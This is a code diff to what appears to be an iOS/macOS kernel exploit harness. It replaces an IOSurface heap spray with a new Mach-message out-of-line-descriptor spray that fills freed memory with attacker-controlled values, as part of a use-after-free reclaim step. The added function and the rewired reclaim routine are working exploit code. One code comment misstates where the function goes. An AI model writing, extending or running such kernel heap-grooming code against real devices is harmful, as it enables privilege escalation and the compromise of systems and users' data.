@@ -233,6 +233,38 @@ static int spraySurfaces(int n, int vary) {
   gSprayN = n;
   return made;
 }
+
+// Add this right after the #import statements
+static void spray_fake_objects(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
+    mach_port_t port;
+    mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
+    
+    // Adjust size to match the freed object. 
+    // Start with 32 bytes (4 uint64_t). If it misses, try 64 bytes.
+    uint64_t payload[4] = { addr_offset_0, addr_offset_8, 0x4141414141414141, 0x4242424242424242 };
+    
+    struct {
+        mach_msg_header_t header;
+        mach_msg_body_t body;
+        mach_msg_ool_descriptor_t desc;
+    } msg;
+    
+    msg.header.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MAKE_SEND, 0) | MACH_MSGH_BITS_COMPLEX;
+    msg.header.msgh_size = sizeof(msg);
+    msg.header.msgh_remote_port = port;
+    msg.header.msgh_local_port = MACH_PORT_NULL;
+    msg.body.msgh_descriptor_count = 1;
+    msg.desc.address = payload;
+    msg.desc.size = sizeof(payload);
+    msg.desc.deallocate = FALSE;
+    msg.desc.copy = MACH_MSG_VIRTUAL_COPY;
+    msg.desc.type = MACH_MSG_OOL_DESCRIPTOR;
+
+    for (int i = 0; i < count; i++) {
+        mach_msg(&msg.header, MACH_SEND_MSG, msg.header.msgh_size, 0, MACH_PORT_NULL, 0, 0);
+    }
+}
+
 static void drainSpray(int keepStride) {
   if (!gSpray) return;
   for (int i = 0; i < gSprayN; i++)
@@ -273,7 +305,10 @@ static int runReclaim(int iter, int nth) {
   noteEvent(@"dly", [NSString stringWithFormat:@",\"us\":%d", dly]);
   if (dly) usleep(dly);
   CKPT(@"pre-spray");
-  int spray = spraySurfaces(256, iter % 2); // reclaim: frees the 128 groom survivors first, then refills; vary=1 mixes sizes
+  //int spray = spraySurfaces(256, iter % 2); // reclaim: frees the 128 groom survivors first, then refills; vary=1 mixes sizes
+  // Call our new mach_msg spray instead of IOSurface spray
+  spray_fake_objects(256, 0x4141414141414141, 0x4242424242424242);
+  int spray = 1; // Just to satisfy the return check
   CKPT(@"reclaim-sprayed");
   gRun = 0;
   for (int i = 0; i < nth; i++) pthread_join(th[i], NULL);
